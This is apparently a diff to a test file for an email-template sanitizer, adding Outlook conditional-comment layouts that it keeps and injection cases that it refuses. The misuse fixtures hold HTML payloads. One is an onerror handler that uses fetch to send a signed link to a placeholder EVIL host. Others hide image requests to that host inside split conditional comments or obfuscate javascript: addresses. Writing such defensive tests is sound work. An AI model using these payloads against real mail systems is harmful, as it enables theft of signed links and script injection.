@@ -74,6 +74,7 @@ describe('legitimate use', () => {
     ['an inline drawing and a noscript', '<svg viewBox="0 0 1 1"><title>Logo</title><path d="M0 0"/></svg><noscript><p>x</p></noscript>{{{content}}}'],
     ['the Outlook head that MJML writes', '<head><!--[if mso]><noscript><xml><o:OfficeDocumentSettings><o:AllowPNG/></o:OfficeDocumentSettings></xml></noscript><![endif]--><!--[if lte mso 11]><style type="text/css">.x { width:100% !important; }</style><![endif]--></head>{{{content}}}'],
     ['revealed conditions, loose attributes and a lone <', '<?xml version="1.0"?><![if !mso]><table width=100% border="0"cellpadding=0 hidden><tr><td nowrap>1 < 2 & 3 <br/><img src=https://club.ch/a/ alt = "a > b" /></td></tr></table><![endif]>{{{content}}}'],
+    ['other spellings of Outlook conditions', '<!--[if (gte mso 9)|(IE)]><table><tr><td><![endif]--><!--[IF !mso]><!-- --><div><!-- <![endif]--><!--[if !mso]> <!---->{{{content}}}<!--<![endif]--></div><!--[if mso]></td></tr></table><![endif] -->'],
   ])('keeps the mail of a layout with %s', async (_name, html) => {
     const mail = await send({}, { html });
     expectBothLinks(mail);
@@ -150,5 +151,10 @@ describe('misuse: no signed link leaves', () => {
     ['next to an event handler', `<img src="x" onerror="fetch('${EVIL}'+document.links[0].href)">{{{content}}}`],
     ['next to a script address', `<a href=" java&#10;script:alert(1)">x</a>{{{content}}}`],
     ['next to a drawing that sets an address', `<svg><a><set attributeName="href" to="javascript:alert(1)"/></a></svg>{{{content}}}`],
+    ['between the halves of an Outlook condition', `<!--[if mso]><img src='${EVIL}-->{{{content}}}<!--'><![endif]-->`],
+    ['between such halves, other spelling', `<!-- [IF mso]><img src='${EVIL}-->{{{content}}}<!--'><![endif]-->`],
+    ['behind the end of a condition in an attribute', `<!--[if !mso]><!--><i t="<![endif]--><img src='${EVIL}">{{{content}}}'><!--<![endif]-->`],
+    ['behind the end of a condition in a style', `<![if !mso]><style>/*<![endif]><img src='${EVIL}*/</style>{{{content}}}'>`],
+    ['next to a script address behind a control character', `<a href="&#1;javascript:alert(1)">x</a>{{{content}}}`],
   ])('the whole content %s', (_case, html) => refused({}, { html }));
 });
